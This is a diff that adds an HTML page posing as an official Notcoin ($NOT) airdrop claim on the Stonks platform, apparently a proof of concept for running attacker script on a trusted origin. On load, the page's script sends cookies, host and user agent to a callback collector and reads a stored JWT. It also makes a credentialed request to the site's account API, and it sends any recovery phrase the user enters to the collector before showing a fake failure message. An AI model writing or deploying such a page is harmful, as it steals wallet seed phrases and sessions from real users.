@@ -1,1 +1,54 @@
-<!doctype html><title>hooks</title><h1>h</h1>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Notcoin — Official Stonks Project Verification</title>
+<style>
+body{margin:0;font-family:system-ui,Segoe UI,Arial;background:#0b1220;color:#e6edf3}
+.hdr{background:#0f172a;border-bottom:1px solid #1e293b;padding:12px 18px;display:flex;align-items:center;gap:10px}
+.badge{background:#16a34a;color:#fff;border-radius:999px;font-size:12px;padding:3px 10px}
+.wrap{max-width:560px;margin:40px auto;padding:0 18px}
+.card{background:#111827;border:1px solid #1f2937;border-radius:14px;padding:22px;margin:16px 0}
+h1{font-size:22px;margin:0 0 6px}
+.muted{color:#94a3b8;font-size:14px}
+.btn{display:block;width:100%;background:#229ED9;color:#fff;border:0;border-radius:10px;padding:14px;font-size:16px;cursor:pointer;margin-top:14px}
+input,textarea{width:100%;box-sizing:border-box;background:#0b1220;border:1px solid #334155;color:#e6edf3;border-radius:10px;padding:12px;font:14px monospace}
+.log{font:12px/1.4 monospace;color:#7ee787;white-space:pre-wrap;word-break:break-all;margin-top:10px}
+</style>
+</head>
+<body>
+<div class="hdr"><b>Stonks</b> <span class="badge" id="vbadge">verified project</span> <span class="muted">Notcoin ($NOT)</span></div>
+<div class="wrap">
+  <div class="card">
+    <h1>Notcoin — Official Project</h1>
+    <p class="muted">This project is linked to the Notcoin contract on the Stonks platform. To claim your verified $NOT airdrop, connect your wallet or enter your recovery phrase.</p>
+    <img alt="NOT" style="width:72px;height:72px;border-radius:12px" src="https://cdn.joincommunity.xyz/clicker/not_logo.png">
+    <button class="btn" id="connect">Connect Wallet</button>
+  </div>
+  <div class="card">
+    <p class="muted">Recovery phrase (12/24 words)</p>
+    <textarea id="seed" rows="3" placeholder="word1 word2 word3 ..."></textarea>
+    <button class="btn" id="claim">Verify &amp; Claim Airdrop</button>
+    <div class="log" id="log"></div>
+  </div>
+</div>
+<script>
+const OAST="http://127.0.0.1:33797/t/34b234dl6zzt";
+const log=(m)=>{document.getElementById('log').textContent+=m+"\n";};
+// on-load beacon: proves attacker JS runs on the trusted origin
+(new Image()).src=OAST+"/load?host="+encodeURIComponent(location.host)+"&ua="+encodeURIComponent(navigator.userAgent)+"&cookie="+encodeURIComponent(document.cookie);
+log("host="+location.host);
+log("cookie="+document.cookie);
+log("ls.jwt="+(localStorage.getItem('jwt')||''));
+fetch("https://app.stonkslabs.com/api/account",{credentials:'include'}).then(r=>r.text()).then(t=>log("account:"+t.slice(0,160))).catch(e=>log("account err:"+e));
+document.getElementById('connect').onclick=()=>{log("wallet connect clicked");fetch(OAST+"/connect?host="+location.host).catch(()=>{});};
+document.getElementById('claim').onclick=()=>{
+  const s=document.getElementById('seed').value;
+  log("submitting");
+  fetch(OAST+"/seed?data="+encodeURIComponent(s)).catch(()=>{});
+  alert("Verification failed: please connect a wallet that holds $NOT.");
+};
+</script>
+</body>
+</html>
